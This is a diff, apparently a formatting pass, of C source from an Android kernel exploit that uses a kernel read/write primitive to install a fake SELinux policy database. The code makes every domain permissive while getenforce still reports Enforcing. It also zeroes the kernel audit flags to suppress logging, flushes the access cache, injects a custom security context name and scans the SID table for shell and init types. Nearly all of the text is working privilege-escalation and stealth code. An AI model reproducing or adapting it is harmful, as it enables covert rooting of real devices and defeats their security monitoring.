@@ -16,9 +16,8 @@
 #include "hvc_rw.h"
 #include "selinux_spoof.h"
 
-static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
-                            uintptr_t page_base, const unsigned char *pdb,
-                            uint32_t init_type);
+static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake, uintptr_t page_base,
+                            const unsigned char *pdb, uint32_t init_type);
 
 static uintptr_t g_pdb_scratch;
 
@@ -39,7 +38,7 @@ static int scr_page_ok(struct hvc_rw *h, uintptr_t va) {
 uintptr_t hvc3_scratch(int fd) {
   if (g_pdb_scratch)
     return g_pdb_scratch;
-  struct hvc_rw h = { .fd = fd, .blk = (uintptr_t)~0ULL };
+  struct hvc_rw h = {.fd = fd, .blk = (uintptr_t)~0ULL};
   /* Preferred scratch: .bss pages that are alignment PADDING between two
    * adrp-referenced objects (both neighbour pages referenced, this one not).
    * Offline scan of the shipped image: a page with no adrp target can still
@@ -48,8 +47,7 @@ uintptr_t hvc3_scratch(int fd) {
    * ~310s -> security_compute_av NULL deref).  Isolated padding pages belong
    * to no object, so the kernel never writes them.  Highest first. */
   static const uintptr_t scr_prefer[] = {
-    0x42da000ULL, 0x42d1000ULL, 0x41ac000ULL,
-    0x41a5000ULL, 0x4196000ULL, 0x418e000ULL,
+      0x42da000ULL, 0x42d1000ULL, 0x41ac000ULL, 0x41a5000ULL, 0x4196000ULL, 0x418e000ULL,
   };
   for (size_t i = 0; i < sizeof(scr_prefer) / sizeof(scr_prefer[0]); i++) {
     uintptr_t va = canon_addr(KIMAGE_TEXT_BASE + scr_prefer[i]);
@@ -78,10 +76,8 @@ uintptr_t hvc3_scratch(int fd) {
    * and we never touch the live selinux_state/avc pages. */
   if (hi > lo + 0x200000)
     lo = hi - 0x200000;
-  uintptr_t banned_avc =
-      canon_addr(KIMAGE_TEXT_BASE + SELINUX_AVC_OFF) & ~0xfffULL;
-  uintptr_t banned_state =
-      canon_addr(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF) & ~0xfffULL;
+  uintptr_t banned_avc = canon_addr(KIMAGE_TEXT_BASE + SELINUX_AVC_OFF) & ~0xfffULL;
+  uintptr_t banned_state = canon_addr(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF) & ~0xfffULL;
   for (uintptr_t va = hi; va > lo; va -= 0x1000) {
     if (va == banned_avc || va == banned_state)
       continue;
@@ -112,7 +108,7 @@ uintptr_t hvc3_scratch(int fd) {
  * permissive bits; getenforce stays Enforcing. */
 void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
                         uint32_t init_type) {
-  struct hvc_rw h = { .fd = fd, .blk = (uintptr_t)~0ULL };
+  struct hvc_rw h = {.fd = fd, .blk = (uintptr_t)~0ULL};
   /* The redirect target is global for the whole kernel, so it must live in
    * memory that no dead process can free.  Prefer the persistent .bss page. */
   uintptr_t fake = hvc3_scratch(fd);
@@ -121,8 +117,7 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
   }
   static unsigned char pdb[0x800];
   int rok = (hvc_read_at(&h, (uintptr_t)policy, pdb, 0x400) == 0) &&
-            (hvc_read_at(&h, (uintptr_t)policy + 0x400, pdb + 0x400,
-                        0x400) == 0);
+            (hvc_read_at(&h, (uintptr_t)policy + 0x400, pdb + 0x400, 0x400) == 0);
   pr_info("hvc3: policydb hdr read ok=%d (policy=%016llx)\n", rok,
           (unsigned long long)policy);
   if (!rok) {
@@ -173,8 +168,7 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
   for (int i = 0; i < nn; i++) {
     unsigned char ebn[0x40];
     memset(ebn, 0, sizeof(ebn));
-    uint64_t next =
-        (i + 1 < nn) ? (uint64_t)(node_base + (i + 1) * 0x40) : 0;
+    uint64_t next = (i + 1 < nn) ? (uint64_t)(node_base + (i + 1) * 0x40) : 0;
     put64(ebn, 0x00, next);
     for (int u = 0; u < 6; u++)
       put64(ebn, 0x08 + u * 8, nmask[i][u]);
@@ -182,10 +176,9 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
     hvc_write_at(&h, node_base + i * 0x40, ebn, sizeof(ebn));
     uint64_t rb = 0;
     hvc_read64(&h, node_base + i * 0x40 + 0x38, &rb);
-    pr_info("hvc3: node[%d]@%016llx start=%u next=%016llx m0=%016llx rb=%016llx\n",
-            i, (unsigned long long)(node_base + i * 0x40),
-            nstart[i], (unsigned long long)next,
-            (unsigned long long)nmask[i][0],
+    pr_info("hvc3: node[%d]@%016llx start=%u next=%016llx m0=%016llx rb=%016llx\n", i,
+            (unsigned long long)(node_base + i * 0x40), nstart[i],
+            (unsigned long long)next, (unsigned long long)nmask[i][0],
             (unsigned long long)rb);
   }
   /* security_compute_av @0x108faa90: x21 = ldar [state+0x50] = the policy
@@ -193,7 +186,7 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
    * .nprim at x21+0x240 (policydb is embedded at +8: DWARF permissive_map
    * @policydb+0x230 == pdb+0x238).  context_struct_to_string instead gets
    * policydb = policy+8 and reads sym_val_to_name at +0xe8 == pdb+0xf0. */
-  put64(pdb, 0x238, (uint64_t)node_base); /* ebitmap.maps */
+  put64(pdb, 0x238, (uint64_t)node_base);   /* ebitmap.maps */
   put32(pdb, 0x240, nstart[nn - 1] + 384u); /* ebitmap.nprim */
   uint64_t zero = 0;
   hvc_write_at(&h, fake, &zero, 8);
@@ -205,14 +198,14 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
   hvc_write_at(&h, st_a3 + SELINUX_POLICY_OFF, &fk, 8);
   hvc_read64(&h, st_a3 + SELINUX_POLICY_OFF, &chk);
   pr_info("hvc3: fake=%016llx writes_ok=%d state.policy %016llx -> %016llx\n",
-          (unsigned long long)fake, wok,
-          (unsigned long long)policy, (unsigned long long)chk);
+          (unsigned long long)fake, wok, (unsigned long long)policy,
+          (unsigned long long)chk);
   if (chk == fk) {
     /* Silence audit_initialized & audit_enabled BEFORE flushing AVC so
      * permissive AVC misses never trigger audit_log / logd.auditd storms. */
     uint64_t audit_zero = 0;
-    hvc_write_at(&h, canon_addr(KIMAGE_TEXT_BASE + AUDIT_INITIALIZED_OFF),
-                 &audit_zero, sizeof(audit_zero));
+    hvc_write_at(&h, canon_addr(KIMAGE_TEXT_BASE + AUDIT_INITIALIZED_OFF), &audit_zero,
+                 sizeof(audit_zero));
     uint32_t big_thr = 0x0f000000u;
     uintptr_t avc_a = canon_addr(KIMAGE_TEXT_BASE + SELINUX_AVC_OFF);
     hvc_write_at(&h, avc_a, &big_thr, sizeof(big_thr));
@@ -222,8 +215,7 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
     uint32_t z_nodes = 0;
     hvc_write_at(&h, avc_a + AVC_ACTIVE_NODES_OFF, &z_nodes, sizeof(z_nodes));
     pr_info("hvc3: avc flush rc=%d\n", fr);
-    pr_success("hvc3: redirect live (nprim=%u nodes=%d ALL permissive)\n",
-               nprim, nn);
+    pr_success("hvc3: redirect live (nprim=%u nodes=%d ALL permissive)\n", nprim, nn);
     hvc3_custom_ctx(&h, fake, page_base, pdb, init_type);
   }
 }
@@ -250,9 +242,8 @@ void hvc3_fake_policydb(int fd, uintptr_t page_base, uint64_t policy,
  * policydb = pdb + 8, device-verified via SVC_CTX_DEBUG dump):
  *   symtab[3] @ pdb+0x60 {htable, size@+0x68lo, nprim@+0x6c}
  *   sym_val_to_name[SYM_TYPES] @ pdb+0xf0 (points at the type-name ptrs) */
-static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
-                            uintptr_t page_base, const unsigned char *pdb,
-                            uint32_t init_type) {
+static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake, uintptr_t page_base,
+                            const unsigned char *pdb, uint32_t init_type) {
   const char *name = getenv("SVC_CTX_NAME");
   if (!name) {
     name = "off";
@@ -280,8 +271,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
       uint64_t v;
       memcpy(&v, pdb + x, 8);
       char line[192];
-      int ln = snprintf(line, sizeof(line), "ctxdbg: pdb+0x%x = %016llx",
-                        x, (unsigned long long)v);
+      int ln = snprintf(line, sizeof(line), "ctxdbg: pdb+0x%x = %016llx", x,
+                        (unsigned long long)v);
       if ((v >> 48) == 0xffffULL) {
         char probe[4][16];
         int okc = 0;
@@ -293,8 +284,7 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
               hvc_read_at(h, (uintptr_t)np, probe[e], 15) == 0) {
             int pr = 1;
             for (int k = 0; k < 15 && probe[e][k]; k++) {
-              if ((unsigned char)probe[e][k] < 32 ||
-                  (unsigned char)probe[e][k] > 126) {
+              if ((unsigned char)probe[e][k] < 32 || (unsigned char)probe[e][k] > 126) {
                 pr = 0;
               }
             }
@@ -304,8 +294,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
           }
         }
         if (okc && ln > 0 && ln < (int)sizeof(line) - 80) {
-          snprintf(line + ln, sizeof(line) - (size_t)ln, "  PTR[%s %s %s %s]",
-                   probe[0], probe[1], probe[2], probe[3]);
+          snprintf(line + ln, sizeof(line) - (size_t)ln, "  PTR[%s %s %s %s]", probe[0],
+                   probe[1], probe[2], probe[3]);
         }
       }
       pr_info("%s\n", line);
@@ -323,8 +313,7 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   int rdok = 1;
   for (uint32_t i = 0; i < nprim && rdok; i += 256) {
     uint32_t n = (nprim - i > 256) ? 256 : nprim - i;
-    if (hvc_read_at(h, (uintptr_t)arr + (uintptr_t)i * 8,
-                    tbuf + i, (size_t)n * 8) != 0) {
+    if (hvc_read_at(h, (uintptr_t)arr + (uintptr_t)i * 8, tbuf + i, (size_t)n * 8) != 0) {
       rdok = 0;
     }
   }
@@ -348,12 +337,13 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   int nowned = hvc3_find_owned(h, page_base, owned, 2);
   if (nowned < 2) {
     pr_warning("hvc3: ctx no owned backing (found=%d) -- keeping real "
-               "names\n", nowned);
+               "names\n",
+               nowned);
     return;
   }
   uintptr_t tabva = owned[0]; /* vtn copy: nprim*8 <= 30528 < 32768 */
-  pr_info("hvc3: ctx owned blocks %016llx %016llx\n",
-          (unsigned long long)owned[0], (unsigned long long)owned[1]);
+  pr_info("hvc3: ctx owned blocks %016llx %016llx\n", (unsigned long long)owned[0],
+          (unsigned long long)owned[1]);
   unsigned char sbuf[64];
   memset(sbuf, 0, sizeof(sbuf));
   memcpy(sbuf, ctx, (size_t)cl + 1);
@@ -390,7 +380,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
     }
   }
   int nrt = renamed > (int)(sizeof(rt) / sizeof(rt[0]))
-                ? (int)(sizeof(rt) / sizeof(rt[0])) : renamed;
+                ? (int)(sizeof(rt) / sizeof(rt[0]))
+                : renamed;
   if (!renamed) {
     pr_warning("hvc3: ctx renamed nothing (init_type=%u)\n", init_type);
     return;
@@ -409,8 +400,7 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
       wok = 0;
       break;
     }
-    if (hvc_write_at(h, tabva + (uintptr_t)i * 8, tbuf + i,
-                     (size_t)n * 8) != 0) {
+    if (hvc_write_at(h, tabva + (uintptr_t)i * 8, tbuf + i, (size_t)n * 8) != 0) {
       hvc_write_at(h, tabva + (uintptr_t)i * 8, obuf, (size_t)n * 8);
       wok = 0;
       break;
@@ -454,8 +444,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   uint32_t st_size = 0;
   memcpy(&st_table, pdb + 0x60, 8);
   memcpy(&st_size, pdb + 0x68, 4);
-  if ((st_table >> 48) != 0xffffULL || st_size < 64 ||
-      st_size > 16384 || (st_size & (st_size - 1)) != 0) {
+  if ((st_table >> 48) != 0xffffULL || st_size < 64 || st_size > 16384 ||
+      (st_size & (st_size - 1)) != 0) {
     /* layout guess missed: dump every (ptr, u32) pair in the symtab region
      * so the real {table,size} for SYM_TYPES can be picked from the log */
     for (uint32_t x = 0x40; x < 0x80; x += 4) {
@@ -464,9 +454,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
       pr_info("ctxsym: pdb+0x%x = %016llx\n", x, (unsigned long long)v);
     }
   }
-  int inj = ((st_table >> 48) == 0xffffULL) && st_size >= 64 &&
-            st_size <= 16384 && (st_size & (st_size - 1)) == 0 &&
-            st_size >= nprim;
+  int inj = ((st_table >> 48) == 0xffffULL) && st_size >= 64 && st_size <= 16384 &&
+            (st_size & (st_size - 1)) == 0 && st_size >= nprim;
   uint64_t tdatum = 0;
   if (inj) {
     uint32_t hi = 0;
@@ -474,8 +463,7 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
       hi = ((hi << 4) | (hi >> 28)) ^ (unsigned char)*p;
     uint32_t bi = hi & (st_size - 1);
     uint64_t node = 0;
-    if (hvc_read_at(h, (uintptr_t)st_table + (uint64_t)bi * 8, &node,
-                    8) == 0) {
+    if (hvc_read_at(h, (uintptr_t)st_table + (uint64_t)bi * 8, &node, 8) == 0) {
       for (int hops = 0; hops < 64 && node; hops++) {
         uint64_t key = 0, data = 0, next = 0;
         char nm[16];
@@ -502,11 +490,10 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   if (!inj) {
     pr_warning("hvc3: ctx symtab probe FAILED (table=%016llx size=%u "
                "datum=%016llx) -- keeping real names\n",
-               (unsigned long long)st_table, st_size,
-               (unsigned long long)tdatum);
+               (unsigned long long)st_table, st_size, (unsigned long long)tdatum);
     return;
   }
-  uintptr_t bktva = owned[1]; /* full 32KB block for size*8 = 0x8000 */
+  uintptr_t bktva = owned[1];          /* full 32KB block for size*8 = 0x8000 */
   uintptr_t nodva = owned[0] + 0x7800; /* past vtn copy (ends 0x7740) */
   uint32_t hh = 0;
   for (const char *p = name; *p; p++)
@@ -564,8 +551,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   int bok = 1;
   for (uint32_t i = 0; i < st_size && bok; i += 256) {
     uint32_t n = (st_size - i > 256) ? 256 : st_size - i;
-    if (hvc_read_at(h, (uintptr_t)st_table + (uint64_t)i * 8, btbuf,
-                    (size_t)n * 8) != 0) {
+    if (hvc_read_at(h, (uintptr_t)st_table + (uint64_t)i * 8, btbuf, (size_t)n * 8) !=
+        0) {
       bok = 0;
       break;
     }
@@ -586,7 +573,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   if (!bok) {
     /* nothing references bktva yet (table not repointed) -> dead data, safe */
     pr_warning("hvc3: ctx symtab copy VERIFY FAIL at owned block %016llx "
-               "-- keeping real names\n", (unsigned long long)owned[1]);
+               "-- keeping real names\n",
+               (unsigned long long)owned[1]);
     return;
   }
   /* merged chain: [0..pos-1]=originals, pos=ours, [pos+1..]=rest */
@@ -622,16 +610,12 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   usleep(400000);
   uint64_t v1 = 0, v2 = 0, v3 = 0;
   uint32_t ai = init_type - 1;
-  if (hvc_read_at(h, bktva + (uint64_t)bk * 8, &v1, 8) != 0 ||
-      v1 != (uint64_t)nodva ||
-      hvc_read_at(h, nodva, &v2, 8) != 0 ||
-      v2 != (pos == 0 ? kv : okey[0]) ||
-      hvc_read_at(h, tabva + (uint64_t)ai * 8, &v3, 8) != 0 ||
-      v3 != (uint64_t)strva) {
+  if (hvc_read_at(h, bktva + (uint64_t)bk * 8, &v1, 8) != 0 || v1 != (uint64_t)nodva ||
+      hvc_read_at(h, nodva, &v2, 8) != 0 || v2 != (pos == 0 ? kv : okey[0]) ||
+      hvc_read_at(h, tabva + (uint64_t)ai * 8, &v3, 8) != 0 || v3 != (uint64_t)strva) {
     pr_warning("hvc3: ctx backing LOST on recheck (v1=%016llx v2=%016llx "
                "v3=%016llx) -- real names\n",
-               (unsigned long long)v1, (unsigned long long)v2,
-               (unsigned long long)v3);
+               (unsigned long long)v1, (unsigned long long)v2, (unsigned long long)v3);
     return;
   }
   uint64_t bt = (uint64_t)bktva;
@@ -648,8 +632,8 @@ static void hvc3_custom_ctx(struct hvc_rw *h, uintptr_t fake,
   hvc_read64(h, fake + 0xf8, &rb);
   pr_info("hvc3: ctx nprim=%u arr=%016llx tab=%016llx renamed=%d "
           "symtab size=%u bucket=%u@%016llx node=%016llx datum=%016llx\n",
-          nprim, (unsigned long long)arr, (unsigned long long)tabva, renamed,
-          st_size, bk, (unsigned long long)bktva, (unsigned long long)nodva,
+          nprim, (unsigned long long)arr, (unsigned long long)tabva, renamed, st_size, bk,
+          (unsigned long long)bktva, (unsigned long long)nodva,
           (unsigned long long)tdatum);
   if (rb != tv) {
     pr_warning("hvc3: ctx repoint verify mismatch\n");
@@ -715,9 +699,11 @@ int scan_sidtab(int fd, struct resolved_sids *res) {
 
   /* Touch /system/bin/sh and toybox so erofs triggers inode_doinit and inserts shell_exec/toolbox_exec into sidtab */
   int sf = open("/system/bin/sh", O_RDONLY);
-  if (sf >= 0) close(sf);
+  if (sf >= 0)
+    close(sf);
   int tb = open("/system/bin/toybox", O_RDONLY);
-  if (tb >= 0) close(tb);
+  if (tb >= 0)
+    close(tb);
 
   uintptr_t state = canon_addr(KIMAGE_TEXT_BASE + SELINUX_STATE_OFF);
   uint64_t policy = 0;
@@ -798,44 +784,56 @@ int scan_sidtab(int fd, struct resolved_sids *res) {
         continue;
       }
       if (sid == 73 && type) {
-        res->init_type = type;   /* u:r:init:s0 -> type ID for permissive_map */
+        res->init_type = type; /* u:r:init:s0 -> type ID for permissive_map */
       }
       switch (type) {
-        case 235:  /* block_device */
-          if (!res->block_dev) res->block_dev = sid;
-          break;
-        case 449:  /* tmpfs */
-          if (!res->tmpfs) res->tmpfs = sid;
-          break;
-        case 475:  /* system_file */
-          if (!res->sys_file) res->sys_file = sid;
-          break;
-        case 498:  /* vendor_file */
-          if (!res->vendor_file) res->vendor_file = sid;
-          break;
-        case 526:  /* system_data_root_file */
-          if (!res->sys_data_root) res->sys_data_root = sid;
-          break;
-        case 527:  /* system_data_file */
-          if (!res->sys_data) res->sys_data = sid;
-          break;
-        case 550:  /* shell_data_file */
-          if (!res->shell_data) res->shell_data = sid;
-          break;
-        case 1386: /* shell */
-          if (!res->shell) res->shell = sid;
-          break;
-        case 1387: /* shell_exec */
-          if (!res->shell_exec) res->shell_exec = sid;
-          break;
-        case 1408: /* toolbox_exec */
-          if (!res->toolbox_exec) res->toolbox_exec = sid;
-          break;
+      case 235: /* block_device */
+        if (!res->block_dev)
+          res->block_dev = sid;
+        break;
+      case 449: /* tmpfs */
+        if (!res->tmpfs)
+          res->tmpfs = sid;
+        break;
+      case 475: /* system_file */
+        if (!res->sys_file)
+          res->sys_file = sid;
+        break;
+      case 498: /* vendor_file */
+        if (!res->vendor_file)
+          res->vendor_file = sid;
+        break;
+      case 526: /* system_data_root_file */
+        if (!res->sys_data_root)
+          res->sys_data_root = sid;
+        break;
+      case 527: /* system_data_file */
+        if (!res->sys_data)
+          res->sys_data = sid;
+        break;
+      case 550: /* shell_data_file */
+        if (!res->shell_data)
+          res->shell_data = sid;
+        break;
+      case 1386: /* shell */
+        if (!res->shell)
+          res->shell = sid;
+        break;
+      case 1387: /* shell_exec */
+        if (!res->shell_exec)
+          res->shell_exec = sid;
+        break;
+      case 1408: /* toolbox_exec */
+        if (!res->toolbox_exec)
+          res->toolbox_exec = sid;
+        break;
       }
     }
   }
 
-  pr_success("rootsvc: sidtab scan: shell=%u shell_exec=%u block=%u data_root=%u data=%u tmpfs=%u sys=%u vendor=%u\n",
-             res->shell, res->shell_exec, res->block_dev, res->sys_data_root, res->sys_data, res->tmpfs, res->sys_file, res->vendor_file);
+  pr_success("rootsvc: sidtab scan: shell=%u shell_exec=%u block=%u data_root=%u data=%u "
+             "tmpfs=%u sys=%u vendor=%u\n",
+             res->shell, res->shell_exec, res->block_dev, res->sys_data_root,
+             res->sys_data, res->tmpfs, res->sys_file, res->vendor_file);
   return res->shell > 0;
 }
